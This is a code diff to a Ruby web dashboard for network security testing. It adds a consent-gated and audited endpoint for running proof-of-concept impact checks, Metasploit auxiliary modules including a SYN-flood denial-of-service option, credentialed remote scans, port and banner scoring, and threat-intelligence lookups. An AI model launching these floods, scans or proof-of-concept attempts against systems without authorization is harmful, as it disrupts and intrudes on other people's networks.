+      NetworkAnalyzer::ImpactAuthorization.status(params['token'].to_s).to_json
+    end
+
+    # Gerçek PoC çalıştırma — çift kapı: açık onay + yetki kapsamı
+    post '/api/impact/run' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      token  = body['token'].to_s
+      target = body['target'].to_s.strip
+      return { status: 'denied', authorized: false, reason: 'token_required' }.to_json if token.empty?
+      return { status: 'error', reason: 'target_required' }.to_json if target.empty?
+
+      ok, info = NetworkAnalyzer::ImpactAuthorization.valid?(token, target: target)
+      return { status: 'denied', authorized: false, reason: info }.to_json unless ok
+
+      allowed, scope_info = NetworkAnalyzer::AuthzScope.authorized?(target, 'impact')
+      return { status: 'denied', authorized: false, reason: scope_info }.to_json unless allowed
+
+      poc_type = (body['poc_type'] || body['type'] || 'marker_reflection').to_s
+      unless NetworkAnalyzer::ImpactVerification.supported.include?(poc_type)
+        return { status: 'error', reason: "unsupported_poc_type: #{poc_type}" }.to_json
+      end
+
+      params_hash = if body['params'].is_a?(Hash)
+                      body['params']
+                    else
+                      (JSON.parse(body['params'].to_s) rescue {})
+                    end
+      params_hash = {} unless params_hash.is_a?(Hash)
+
+      task_id = SecureRandom.hex(8)
+      consent_token = info.is_a?(Hash) ? info[:token].to_s : token
+      audit_start = NetworkAnalyzer::AuthzScope.audit_action(
+        action: 'impact_poc_start', target: target, task_id: task_id,
+        result: { poc_type: poc_type, consent_token: consent_token }
+      )
+      return { status: 'error', reason: 'audit_write_failed' }.to_json unless audit_start[:logged]
+
+      port = (body['port'] || 80).to_i
+      path = body['path'].to_s.strip.empty? ? '/' : body['path'].to_s.strip
+      STATE_MUTEX.synchronize do
+        STATE[:active_scans][task_id] = { status: 'running', tool: 'impact', target: target, started: Time.now.to_f }
+        STATE[:impact_results][task_id] = {
+          task_id: task_id, target: target, poc_type: poc_type,
+          status: 'running', verified: false, simulated: false
+        }
+      end
+
+      Thread.new do
+        begin
+          result = NetworkAnalyzer::ImpactVerification.run(
+            type: poc_type, target: target, port: port, path: path,
+            ssl: body['ssl'] == true, method: (body['method'] || 'GET').to_s,
+            params: params_hash,
+            inject_param: body['inject_param'], template: body['template'],
+            cleanup_template: body['cleanup_template'], marker: body['marker'],
+            username: body['username'], password: body['password'],
+            file_path: body['file_path'], expected_sha256: body['expected_sha256'],
+            timeout: (body['timeout'] || 3).to_i,
+            cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) },
+            on_event: ->(e) { NetworkAnalyzer::DashboardServer.broadcast('impact_progress', e.merge(task_id: task_id)) }
+          )
+          cancelled = NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+          final = result.merge(
+            task_id: task_id, target: target, poc_type: poc_type,
+            consent_token: consent_token,
+            status: cancelled ? 'cancelled' : (result[:error] ? 'error' : 'completed')
+          )
+          STATE_MUTEX.synchronize { STATE[:impact_results][task_id] = final }
+          NetworkAnalyzer::AuthzScope.audit_action(
+            action: 'impact_poc_result', target: target, task_id: task_id,
+            result: { poc_type: poc_type, verified: final[:verified], status: final[:status] }
+          )
+          NetworkAnalyzer::ImpactAuthorization.audit_poc(
+            token: token, target: target, poc_type: poc_type,
+            verified: final[:verified], task_id: task_id
+          )
+          NetworkAnalyzer::DashboardServer.broadcast(cancelled ? 'impact_cancelled' : 'impact_complete', final)
+        rescue => e
+          cancelled = NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+          err = {
+            task_id: task_id, target: target, poc_type: poc_type,
+            status: cancelled ? 'cancelled' : 'error', verified: false, simulated: false,
+            reason: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200)
+          }
+          STATE_MUTEX.synchronize { STATE[:impact_results][task_id] = err }
+          NetworkAnalyzer::DashboardServer.broadcast(cancelled ? 'impact_cancelled' : 'impact_complete', err)
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+
+      { task_id: task_id, status: 'started', target: target, poc_type: poc_type }.to_json
+    end
+
+    get '/api/impact/status/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      r = STATE_MUTEX.synchronize { STATE[:impact_results][id] }
+      r ? r.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    post '/api/impact/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      ok = STATE_MUTEX.synchronize do
+        st = STATE[:active_scans][id]
+        if st
+          st[:cancel] = true
+          st[:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('impact_cancelled', { task_id: id, status: 'cancelled' }) if ok
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
     end
 
     # /api/msf — metasploit/auxiliary (POST)
@@ -2274,28 +6095,41 @@ module NetworkAnalyzer
       body   = JSON.parse(request.body.read) rescue {}
       target = body['target'].to_s.strip
       return { error: 'No target' }.to_json if target.empty?
-      opts    = body['options'] || {}
-      scan_type = opts['scan_type'] || 'vuln'
+      scan_type = (body['options'] || {})['scan_type'] || 'scanner_port'
+      module_map = {
+        'scanner_port' => :scanner_port, 'port' => :scanner_port,
+        'scanner_smb'  => :scanner_smb,  'smb'  => :scanner_smb,
+        'scanner_ssh'  => :scanner_ssh,  'ssh'  => :scanner_ssh,
+        'dos_synflood' => :dos_synflood, 'dos'  => :dos_synflood, 'synflood' => :dos_synflood,
+        'gather_dns'   => :gather_dns,   'dns'  => :gather_dns,
+        'vuln'         => :vuln
+      }
+      module_name = module_map[scan_type.to_s] || :scanner_port
       task_id = SecureRandom.hex(8)
+      opts    = (body['options'] || {}).transform_keys(&:to_sym).merge(task_id: task_id)
       STATE_MUTEX.synchronize do
-        STATE[:active_scans][task_id] = { status: 'running', tool: 'metasploit', target: target, started: Time.now.to_f }
+        STATE[:active_scans][task_id] = { status: 'running', tool: 'metasploit', module: module_name, target: target, started: Time.now.to_f }
       end
       Thread.new do
         begin
-          results = case scan_type
-                    when 'vuln'    then self.class.scan_vulnerabilities(target)
-                    when 'port'    then self.class.run_auxiliary(:scanner_port, target, opts)
-                    when 'smb'     then self.class.run_auxiliary(:scanner_smb, target, opts)
-                    when 'ssh'     then self.class.run_auxiliary(:scanner_ssh, target, opts)
-                    else                self.class.scan_vulnerabilities(target)
+          results = if module_name == :vuln
+                      NetworkAnalyzer::DashboardServer.scan_vulnerabilities(target, nil, task_id)
+                    else
+                      NetworkAnalyzer::DashboardServer.run_auxiliary(module_name, target, opts)
                     end
-          self.class.broadcast('msf_complete', results)
-          self.class.broadcast('log', { tool: 'metasploit', message: "#{scan_type} tamamlandı: #{target}", type: 'warning' })
+          result_payload = results.merge(task_id: task_id, module: module_name, target: target)
+          STATE_MUTEX.synchronize { STATE[:auxiliary_results][task_id.to_s] = result_payload }
+          if NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+            NetworkAnalyzer::DashboardServer.broadcast('msf_cancelled', { task_id: task_id, module: module_name, target: target })
+          else
+            NetworkAnalyzer::DashboardServer.broadcast('msf_complete', result_payload)
+            NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'metasploit', message: "#{module_name} tamamlandı: #{target}", type: 'warning' })
+          end
         rescue => e
-          self.class.broadcast('log', { tool: 'metasploit', message: "Hata: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'metasploit', message: "Hata: #{NetworkAnalyzer::DashboardServer.safe_text(e.message, 160)}", type: 'error' })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
@@ -2346,7 +6180,7 @@ module NetworkAnalyzer
                 if (results[:total_requests] % 50).zero?
                   elapsed = Time.now.to_f - results[:start]
                   rps = elapsed > 0 ? (results[:successful] / elapsed).round(1) : 0
-                  self.class.broadcast('stress_progress', {
+                  NetworkAnalyzer::DashboardServer.broadcast('stress_progress', {
                     sent: results[:total_requests], errors: results[:errors],
                     rps: rps, percent: [(elapsed / duration * 100).round, 100].min,
                     avg_latency: results[:times].empty? ? 0 : (results[:times].sum / results[:times].size).round(1)
@@ -2369,12 +6203,12 @@ module NetworkAnalyzer
             avg_latency_ms: avg, min_latency_ms: sorted.first || 0, max_latency_ms: sorted.last || 0,
             p95_latency_ms: p95, req_per_sec: rps, loss_percent: loss_pct, network_status: status
           )
-          self.class.broadcast('stress_complete', final)
+          NetworkAnalyzer::DashboardServer.broadcast('stress_complete', final)
         rescue => e
-          self.class.broadcast('log', { tool: 'stress', message: "Hata: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'stress', message: "Hata: #{e.message}", type: 'error' })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
@@ -2387,19 +6221,26 @@ module NetworkAnalyzer
       target    = body['target'].to_s.strip
       return { error: 'No target' }.to_json if target.empty?
       opts      = body['options'] || {}
+      credentials = {}
+      %w[username user].each do |key|
+        value = (opts[key] || body[key]).to_s.strip
+        credentials['username'] = value unless value.empty?
+      end
+      password = (opts['password'] || body['password']).to_s
+      credentials['password'] = password unless password.empty?
+      credentials = nil if credentials.empty?
       task_id   = SecureRandom.hex(8)
       STATE_MUTEX.synchronize do
         STATE[:active_scans][task_id] = { status: 'running', tool: 'remote', target: target, started: Time.now.to_f }
       end
       Thread.new do
         begin
-          session_id = self.class.scan_remote_network(target, nil)
-          self.class.broadcast('log', { tool: 'remote_test', message: "Remote scan başladı: #{target} (session: #{session_id})", type: 'info' })
+          session_id = NetworkAnalyzer::DashboardServer.scan_remote_network(target, credentials, task_id, opts)
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'remote_test', message: "Remote scan başladı: #{target} (session: #{session_id})", type: 'info' })
         rescue => e
-          self.class.broadcast('log', { tool: 'remote_test', message: "Hata: #{e.message}", type: 'error' })
-        ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'remote_test', message: "Hata: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
@@ -2417,27 +6258,221 @@ module NetworkAnalyzer
       end
       Thread.new do
         begin
-          # Port scan + vuln check + score hesapla
-          open_risky = []
-          [21,22,23,25,80,443,445,3306,3389,5432,8080].each do |port|
+          # Gerçek port/banner taraması + gerçek SecurityScorer değerlendirmesi.
+          open_ports = []
+          [21, 22, 23, 25, 80, 443, 445, 3306, 3389, 5432, 8080].each do |port|
+            break if NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
             begin
-              Timeout.timeout(1) { TCPSocket.new(target, port).close }
-              open_risky << port if [23, 21, 3389, 445].include?(port)
-            rescue; end
+              sock = Socket.tcp(target, port, connect_timeout: 1)
+              sock.close
+              open_ports << {
+                port: port, service: NetworkAnalyzer::DashboardServer.guess_service(port),
+                banner: NetworkAnalyzer::DashboardServer.safe_text(
+                  NetworkAnalyzer::DashboardServer.grab_banner(target, port).to_s, 200
+                )
+              }
+            rescue
+            end
           end
-          score  = [100 - (open_risky.length * 15), 0].max
-          grade  = score >= 90 ? 'A' : score >= 75 ? 'B' : score >= 60 ? 'C' : score >= 40 ? 'D' : 'F'
-          result = { target: target, score: score, grade: grade, risky_ports: open_risky }
-          self.class.broadcast('security_result', result)
-          self.class.broadcast('log', { tool: 'security_scorer', message: "#{target}: Score #{score}/100 (#{grade})", type: score > 70 ? 'success' : 'warning' })
+          vulnerabilities = open_ports.flat_map do |p|
+            NetworkAnalyzer::DashboardServer.check_service_vulns(p[:port], p[:banner])
+              .map { |v| v.merge(port: p[:port]) }
+          end
+          scan_results = {
+            interface: nil,
+            network: { target: target, hosts: [target] },
+            ports: { open_ports: open_ports }, vulnerabilities: vulnerabilities,
+            dns: {}, http_tests: {}
+          }
+          scored = NetworkAnalyzer::SecurityScorer.calculate(scan_results)
+          score  = scored[:overall_score]
+          grade  = scored[:grade]
+          result = {
+            target: target, score: score, grade: grade,
+            security_score: score, risk_score: (100 - score), method: 'security_scorer',
+            risky_ports: open_ports.select { |p| [23, 21, 3389, 445].include?(p[:port]) }.map { |p| p[:port] },
+            findings: scored[:findings], categories: scored[:categories],
+            recommendations: scored[:recommendations]
+          }
+          if NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+            NetworkAnalyzer::DashboardServer.broadcast('security_cancelled', { task_id: task_id, target: target })
+          else
+            NetworkAnalyzer::DashboardServer.broadcast('security_result', result)
+            NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'security_scorer', message: "#{target}: Security Score #{score}/100 (#{grade})", type: score > 70 ? 'success' : 'warning' })
+          end
         rescue => e
-          self.class.broadcast('log', { tool: 'security_scorer', message: "Hata: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'security_scorer', message: "Hata: #{e.message}", type: 'error' })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
+    end
+
+    # Gerçek threat intel: DNSBL + yerel IOC + opsiyonel AbuseIPDB/VirusTotal.
+    # API anahtarı yoksa kaynak "unavailable" olarak açıkça raporlanır; sabit sonuç üretilmez.
+    def self.http_json(url, headers = {}, timeout = 5)
+      uri = URI.parse(url)
+      http = Net::HTTP.new(uri.host, uri.port)
+      http.use_ssl = (uri.scheme == 'https')
+      http.open_timeout = timeout
+      http.read_timeout = timeout
+      req = Net::HTTP::Get.new(uri.request_uri)
+      headers.each { |k, v| req[k] = v }
+      res = http.request(req)
+      body = res.body.to_s
+      [res.code.to_i, body.empty? ? {} : JSON.parse(body)]
+    rescue => e
+      [nil, { 'error' => safe_text(e.message, 200) }]
+    end
+
+    def self.local_ioc_source(target, ips)
+      path = File.expand_path('../../config/threat_indicators.json', __dir__)
+      unless File.exist?(path)
+        return { name: 'local_ioc', status: 'unavailable', malicious: false, confidence: 0,
+                 detail: "#{path} bulunamadı; gerçek IOC listesi eklenmedi." }
+      end
+      data = JSON.parse(File.read(path)) rescue {}
+      indicators = data['indicators'] || data[:indicators] || []
+      indicators = [] unless indicators.is_a?(Array)
+      host = target.to_s.downcase
+      found = nil
+      indicators.each do |ioc|
+        value = ioc['value'].to_s.downcase
+        next if value.empty?
+        hit = case ioc['type'].to_s.downcase
+              when 'ip'    then ips.any? { |ip| ip.to_s.downcase == value }
+              when 'cidr'  then ips.any? { |ip| (IPAddr.new(value).include?(IPAddr.new(ip)) rescue false) }
+              when 'domain' then host == value || host.end_with?(".#{value}")
+              else false
+              end
+        if hit
+          found = ioc
+          break
+        end
+      end
+      if found
+        conf = { 'high' => 90, 'medium' => 70, 'low' => 40 }[found['severity'].to_s.downcase] || 70
+        { name: 'local_ioc', status: 'listed', malicious: true, confidence: conf,
+          detail: "IOC eşleşmesi: #{found['value']} (#{found['severity'] || 'unknown'})" }
+      else
+        { name: 'local_ioc', status: 'clean', malicious: false, confidence: 0,
+          detail: "#{indicators.length} IOC kontrol edildi, eşleşme yok." }
+      end
+    rescue => e
+      { name: 'local_ioc', status: 'error', malicious: false, confidence: 0,
+        detail: safe_text(e.message, 200) }
+    end
+
+    def self.dnsbl_source(ip)
+      unless ip && ip.match?(/\A(?:\d{1,3}\.){3}\d{1,3}\z/)
+        return { name: 'dnsbl', status: 'skipped', malicious: false, confidence: 0,
+                 detail: 'DNSBL yalnızca IPv4 adreslerinde çalışır.' }
+      end
+      zones = ENV.fetch('THREAT_DNSBL_ZONES', 'zen.spamhaus.org,bl.spamcop.net,dnsbl.sorbs.net')
+                  .split(',').map(&:strip).reject(&:empty?)
+      reversed = ip.split('.').reverse.join('.')
+      listed = []
+      errors = []
+      zones.each do |zone|
+        begin
+          answer = Timeout.timeout(3) { Resolv.getaddress("#{reversed}.#{zone}") }.to_s
+          listed << zone if answer.start_with?('127.')
+        rescue Resolv::ResolvError
+          # listelenmemiş
+        rescue => e
+          errors << "#{zone}: #{safe_text(e.message, 80)}"
+        end
+      end
+      if listed.any?
+        { name: 'dnsbl', status: 'listed', malicious: true, confidence: 75,
+          detail: "Listelenen DNSBL: #{listed.join(', ')}" }
+      elsif errors.any?
+        { name: 'dnsbl', status: 'error', malicious: false, confidence: 0,
+          detail: errors.join(' | ') }
+      else
+        { name: 'dnsbl', status: 'clean', malicious: false, confidence: 0,
+          detail: "#{zones.length} DNSBL sorgulandı, listeleme yok." }
+      end
+    end
+
+    def self.abuseipdb_source(ip)
+      key = ENV['ABUSEIPDB_API_KEY']
+      unless key && !key.strip.empty? && ip
+        return { name: 'abuseipdb', status: 'unavailable', malicious: false, confidence: 0,
+                 detail: 'ABUSEIPDB_API_KEY tanımlı değil.' }
+      end
+      url = "https://api.abuseipdb.com/api/v2/check?ipAddress=#{ip}&maxAgeInDays=90"
+      code, body = http_json(url, { 'Key' => key, 'Accept' => 'application/json' }, 6)
+      if code == 200
+        score = body.dig('data', 'abuseConfidenceScore').to_i
+        { name: 'abuseipdb', status: score.positive? ? 'listed' : 'clean',
+          malicious: score >= 25, confidence: score,
+          detail: "abuseConfidenceScore=#{score}" }
+      else
+        { name: 'abuseipdb', status: 'error', malicious: false, confidence: 0,
+          detail: safe_text(body['error'] || "HTTP #{code}", 200) }
+      end
+    end
+
+    def self.virustotal_source(ip)
+      key = ENV['VIRUSTOTAL_API_KEY']
+      unless key && !key.strip.empty? && ip
+        return { name: 'virustotal', status: 'unavailable', malicious: false, confidence: 0,
+                 detail: 'VIRUSTOTAL_API_KEY tanımlı değil.' }
+      end
+      code, body = http_json("https://www.virustotal.com/api/v3/ip_addresses/#{ip}",
+                             { 'x-apikey' => key }, 8)
+      if code == 200
+        stats = body.dig('data', 'attributes', 'last_analysis_stats') || {}
+        bad = stats['malicious'].to_i
+        total = stats.values.map(&:to_i).sum
+        pct = total.positive? ? (bad.to_f / total * 100).round : 0
+        { name: 'virustotal', status: bad.positive? ? 'listed' : 'clean',
+          malicious: bad.positive?, confidence: pct,
+          detail: "malicious=#{bad}/#{total} (#{pct}%)" }
+      else
+        { name: 'virustotal', status: 'error', malicious: false, confidence: 0,
+          detail: safe_text(body.dig('error', 'message') || "HTTP #{code}", 200) }
+      end
+    end
+
+    def self.check_threat(target, task_id = nil)
+      target = safe_text(target, 200).strip
+      cancelled = -> { task_id && scan_cancelled?(task_id) }
+      resolved = begin
+        Resolv.getaddresses(target).map(&:to_s).reject(&:empty?)
+      rescue
+        []
+      end
+      ips = resolved.empty? && target.match?(/\A(?:\d{1,3}\.){3}\d{1,3}\z/) ? [target] : resolved
+      sources = []
+
+      sources << local_ioc_source(target, ips)
+      return { ip: target, cancelled: true } if cancelled.call
+
+      ips.each do |ip|
+        sources << dnsbl_source(ip).merge(ip: ip)
+        return { ip: target, cancelled: true } if cancelled.call
+        sources << abuseipdb_source(ip).merge(ip: ip)
+        return { ip: target, cancelled: true } if cancelled.call
+        sources << virustotal_source(ip).merge(ip: ip)
+        return { ip: target, cancelled: true } if cancelled.call
+      end
+
+      malicious = sources.any? { |s| s[:malicious] }
+      confidence = sources.map { |s| s[:confidence].to_i }.max || 0
+      degraded = sources.any? { |s| %w[error unavailable skipped].include?(s[:status]) }
+      verdict = if malicious then 'MALICIOUS'
+                elsif degraded then 'NO_LISTING_PARTIAL_COVERAGE'
+                else 'NO_LISTING'
+                end
+      {
+        ip: target, resolved_ips: ips, malicious: malicious, confidence: confidence,
+        verdict: verdict, sources: sources, checked_at: Time.now.iso8601,
+        note: 'Sonuçlar sorgulanan kaynakların gerçek yanıtlarıdır; API anahtarı olmayan kaynaklar unavailable olarak belirtilir.'
+      }
     end
 
     # /api/threat — threat intel (POST alias)
@@ -2452,12 +6487,27 @@ module NetworkAnalyzer
       end
       Thread.new do
         begin
-          result = { ip: target, malicious: false, confidence: 0, sources: [] }
-          self.class.broadcast('threat_result', result)
-          self.class.broadcast('log', { tool: 'threat_intel', message: "#{target}: Threat level #{result[:confidence]}%", type: 'info' })
+          result = NetworkAnalyzer::DashboardServer.check_threat(target, task_id)
+          if result[:cancelled] || NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+            NetworkAnalyzer::DashboardServer.broadcast('threat_cancelled', { task_id: task_id, target: target })
+          else
+            result[:task_id] = task_id
+            STATE_MUTEX.synchronize { STATE[:threat_results][task_id.to_s] = result }
+            NetworkAnalyzer::DashboardServer.broadcast('threat_result', result)
+            NetworkAnalyzer::DashboardServer.broadcast('log', {
+              tool: 'threat_intel',
+              message: "#{target}: #{result[:verdict]} · #{result[:confidence]}% (#{result[:sources].length} kaynak)",
+              type: result[:malicious] ? 'error' : 'info'
+            })
+          end
+        rescue => e
+          NetworkAnalyzer::DashboardServer.broadcast('threat_result', {
+            ip: target, task_id: task_id, malicious: false, confidence: 0,
+            verdict: 'ERROR', sources: [], error: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200)
+          })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
@@ -2477,7 +6527,7 @@ module NetworkAnalyzer
           targets.each do |host|
             5.times do
               t0 = Time.now
-              self.class.ping_host(host, 2)
+              NetworkAnalyzer::DashboardServer.ping_host(host, 2)
               times << ((Time.now - t0) * 1000).round(1)
             end
           end
@@ -2495,18 +6545,18 @@ module NetworkAnalyzer
             jitter_ms: jitter, packet_loss_pct: loss_pct,
             mtu: 1500, quality_score: score, grade: grade
           }
-          self.class.broadcast('bandwidth_result', result)
+          NetworkAnalyzer::DashboardServer.broadcast('bandwidth_result', result)
         rescue => e
-          self.class.broadcast('log', { tool: 'bandwidth', message: "Hata: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'bandwidth', message: "Hata: #{e.message}", type: 'error' })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
     end
 
-    # /api/http — HTTP deep scan (POST alias)
+    # /api/http — HTTP GET testi (POST alias; TLS bilgisi gerçek el sıkışmadan)
     post '/api/http' do
       content_type :json
       body   = JSON.parse(request.body.read) rescue {}
@@ -2527,14 +6577,21 @@ module NetworkAnalyzer
           http.open_timeout = 5; http.read_timeout = 10
           resp = http.request(Net::HTTP::Get.new(uri.request_uri))
           ms   = ((Time.now - t0) * 1000).round(1)
-          result = { url: url, status_code: resp.code.to_i, response_ms: ms, server: resp['server'] }
-          self.class.broadcast('http_result', result)
-          self.class.broadcast('log', { tool: 'http_tester', message: "#{url}: #{resp.code} in #{ms}ms", type: 'info' })
+          result = {
+            url: url, status_code: resp.code.to_i, response_ms: ms, server: resp['server'],
+            headers: resp.to_hash.transform_values(&:first),
+            location: resp['location'],
+            redirects_to_https: resp['location'].to_s.start_with?('https://'),
+            method: 'http_get'
+          }
+          result.merge!(NetworkAnalyzer::DashboardServer.tls_probe(uri.host, uri.port)) if uri.scheme == 'https'
+          NetworkAnalyzer::DashboardServer.broadcast('http_result', result)
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'http_tester', message: "#{url}: #{resp.code} in #{ms}ms", type: 'info' })
         rescue => e
-          self.class.broadcast('log', { tool: 'http_tester', message: "#{target}: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'http_tester', message: "#{target}: #{e.message}", type: 'error' })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
@@ -2571,7 +6628,7 @@ module NetworkAnalyzer
           STATE[:reports] ||= {}
           STATE[:reports][report_id] = report
         end
-        self.class.broadcast('report_ready', { filename: report_id, report_id: report_id })
+        NetworkAnalyzer::DashboardServer.broadcast('report_ready', { filename: report_id, report_id: report_id })
       end
       { task_id: task_id, status: 'started' }.to_json
     end
@@ -2604,14 +6661,16 @@ module NetworkAnalyzer
             broadcast('devices_ready', { count: devices.length, devices: devices })
             add_network_event('auto_start', "#{devices.length} cihaz bulundu")
 
-            # Yabancı cihaz uyarısı
-            unknown_count = devices.count { |d| d[:mac].nil? || d[:hostname].nil? }
-            if unknown_count > 0
+            # Kimliği doğrulanamayan cihaz uyarısı (randomize MAC / üretici bilinmiyor)
+            unknown = devices.select do |d|
+              d[:hostname].nil? && (d[:vendor].nil? || d[:vendor] == 'Unknown' || d[:vendor].to_s.include?('Randomized'))
+            end
+            if unknown.any?
               push_alert(
-                severity:       :medium,
-                title:          'Bilinmeyen Cihazlar Tespit Edildi',
-                detail:         "#{unknown_count} bilinmeyen cihaz ağda mevcut",
-                recommendation: 'Cihazları doğrulamak için /api/devices/unknown endpoint\'ini kullanın'
+                severity:       :low,
+                title:          'Cihaz kimliği doğrulanamadı',
+                detail:         "#{unknown.length} cihazın MAC adresi randomize / üretici bilinmiyor (örn. telefonlar)",
+                recommendation: 'Detay için Network > Device Info panelini veya /api/devices/unknown kullanın'
               )
             end
           else
